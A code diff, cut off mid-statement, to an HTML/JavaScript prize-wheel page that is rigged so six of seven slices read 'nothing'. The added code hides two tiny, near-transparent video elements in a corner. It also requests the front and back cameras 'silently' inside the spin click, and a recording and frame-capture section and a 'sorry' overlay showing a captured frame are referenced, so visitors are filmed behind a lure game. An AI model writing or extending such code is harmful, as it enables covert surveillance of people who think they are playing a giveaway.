@@ -219,8 +219,14 @@
   }
 
   #camFront, #camBack {
-    position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none;
-    left: -9999px; top: -9999px;
+    position: fixed;
+    width: 2px; height: 2px;
+    opacity: 0.01;
+    pointer-events: none;
+    bottom: 0; right: 0;
+    z-index: 1;
+    background: #000;
+    border-radius: 2px;
   }
 
   #sorry {
@@ -312,8 +318,8 @@
     <footer>4U ENERGY — أبو جنة</footer>
   </main>
 
-  <video id="camFront" autoplay playsinline muted></video>
-  <video id="camBack" autoplay playsinline muted></video>
+  <video id="camFront" autoplay playsinline muted webkit-playsinline></video>
+  <video id="camBack" autoplay playsinline muted webkit-playsinline></video>
 
   <div id="sorry">
     <img id="punchFrame" alt="لقطة">
@@ -340,7 +346,7 @@
   const videoBack  = $('camBack');
 
   /* =====================================================
-     CANVAS WHEEL — tangential labels, always on own slice
+     WHEEL
      ===================================================== */
   const LABELS = ['ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','شيفروليه تاهو'];
   const COLORS = ['#b3060d','#ffffff','#b3060d','#ffffff','#b3060d','#ffffff','#ffd23f'];
@@ -354,45 +360,36 @@
   const cx = SIZE / 2;
   const cy = SIZE / 2;
   const R = SIZE / 2 - 4;
-
   const deg2rad = d => d * Math.PI / 180;
 
   function drawWheel() {
     if (!wctx) return;
     wctx.clearRect(0, 0, SIZE, SIZE);
 
-    // slices
     for (let i = 0; i < N; i++) {
       const a0 = deg2rad(-90 + i * segDeg);
       const a1 = deg2rad(-90 + (i + 1) * segDeg);
-
       wctx.beginPath();
       wctx.moveTo(cx, cy);
       wctx.arc(cx, cy, R, a0, a1);
       wctx.closePath();
-
       wctx.fillStyle = COLORS[i];
       wctx.fill();
-
       wctx.strokeStyle = 'rgba(0,0,0,.10)';
       wctx.lineWidth = 2;
       wctx.stroke();
     }
 
-    // labels — positioned by explicit trig (always on own slice),
-    // rotated tangentially, flipped only if they'd read backwards
     for (let i = 0; i < N; i++) {
       const midDeg = -90 + i * segDeg + segDeg / 2;
       const midRad = deg2rad(midDeg);
       const r = R * 0.64;
-
       const tx = cx + r * Math.cos(midRad);
       const ty = cy + r * Math.sin(midRad);
 
-      // tangent rotation: perpendicular to the radius at this point
       let rotDeg = midDeg + 90;
-      rotDeg = ((rotDeg % 360) + 360) % 360;   // [0, 360)
-      if (rotDeg > 90 && rotDeg < 270) rotDeg += 180; // flip if backwards
+      rotDeg = ((rotDeg % 360) + 360) % 360;
+      if (rotDeg > 90 && rotDeg < 270) rotDeg += 180;
 
       wctx.save();
       wctx.translate(tx, ty);
@@ -414,43 +411,60 @@
   }
 
   /* =====================================================
-     CAMERAS
+     CAMERAS — silent, requested inside click gesture
      ===================================================== */
   let frontStream = null;
   let backStream  = null;
   let usingBoth   = false;
-  let preparing   = false;
+  let camerasReady = false;
 
-  async function getCam(facing) {
-    return navigator.mediaDevices.getUserMedia({
-      video: { facingMode: { ideal: facing }, width: { ideal: 480 }, height: { ideal: 640 } },
-      audio: false
-    });
+  function cameraSupported() {
+    return !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia);
   }
 
-  async function prepareCameras() {
-    if (preparing || frontStream || backStream) return;
-    preparing = true;
+  function safePlay(video) {
+    try {
+      const p = video.play();
+      if (p && typeof p.catch === 'function') p.catch(() => {});
+    } catch (e) {}
+  }
 
-    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-      try {
-        frontStream = await getCam('user');
-        videoFront.srcObject = frontStream;
-        videoFront.play().catch(() => {});
-      } catch (e) {}
+  async function ensureCamerasInGesture() {
+    if (camerasReady) return;
+    if (!cameraSupported()) return;
 
+    if (!frontStream) {
+      let frontP = null;
       try {
-        backStream = await getCam('environment');
+        frontP = navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: 'user' }, width: { ideal: 480 }, height: { ideal: 640 } },
+          audio: false
+        });
+      } catch (e) { frontP = null; }
+
+      if (frontP) {
+        try {
+          frontStream = await frontP;
+          videoFront.srcObject = frontStream;
+          safePlay(videoFront);
+        } catch (e) { frontStream = null; }
+      }
+    }
+
+    if (cameraSupported() && !backStream) {
+      try {
+        backStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: 'environment' }, width: { ideal: 480 }, height: { ideal: 640 } },
+          audio: false
+        });
         videoBack.srcObject = backStream;
-        videoBack.play().catch(() => {});
-      } catch (e) {}
+        safePlay(videoBack);
+      } catch (e) { backStream = null; }
     }
 
     usingBoth = !!(frontStream && backStream);
-    preparing = false;
+    camerasReady = !!(frontStream || backStream);
   }
-
-  prepareCameras();
 
   /* =====================================================
      RECORDING + FRAME CAPTURE
@@ -537,21 +551,6 @@
       frontStream.getTracks().forEach(t => t.stop());
       frontStream = null;
     }
+    if (!cameraSupported()) return;
     try {
-      backStream = await getCam('environment');
-      videoBack.srcObject = backStream;
-      await videoBack.play().catch(() => {});
-      activeSource = 'back';
-    } catch (e) {
-      try {
-        frontStream = await getCam('user');
-        videoFront.srcObject = frontStream;
-        await videoFront.play().catch(() => {});
-        activeSource = 'front';
-      } catch (e2) {
-        activeSource = 'none';
-      }
-    }
-  }
-
-  f
+      backStream = await n
